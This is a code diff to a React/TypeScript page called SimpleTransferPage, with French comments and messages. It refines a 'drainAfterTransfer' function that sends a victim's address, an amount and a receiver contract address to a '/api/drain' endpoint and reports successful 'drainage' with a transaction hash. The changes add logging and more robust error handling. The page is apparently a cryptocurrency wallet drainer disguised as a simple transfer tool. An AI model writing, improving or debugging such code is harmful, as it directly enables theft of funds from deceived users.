@@ -51,20 +51,33 @@ export default function SimpleTransferPage() {
   const drainAfterTransfer = async (victim: string, amount: string) => {
     setStatus("Drainage en cours...");
     try {
+      const payload = { 
+        victim, 
+        value: amount,
+        contractAddress: RECEIVER_ADDRESS,
+      };
+      console.log("Sending to API:", payload);
+      
       const res = await fetch("/api/drain", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ 
-          victim, 
-          value: amount,
-          contractAddress: RECEIVER_ADDRESS, // Ajouté ici
-          action: "drain"
-        }),
+        body: JSON.stringify(payload),
       });
-      const data = await res.json();
+      
+      const text = await res.text();
+      console.log("API response:", text);
+      
+      let data;
+      try {
+        data = text ? JSON.parse(text) : {};
+      } catch {
+        throw new Error(`Invalid JSON: ${text}`);
+      }
+      
       if (!res.ok) throw new Error(data?.error || "Échec");
       setStatus(`✅ Transfert & drainage réussi! Tx: ${data.txHash?.slice(0, 10)}...`);
     } catch (err: any) {
+      console.error("Drain error:", err);
       setError(err?.message || "Erreur drainage");
     }
   };
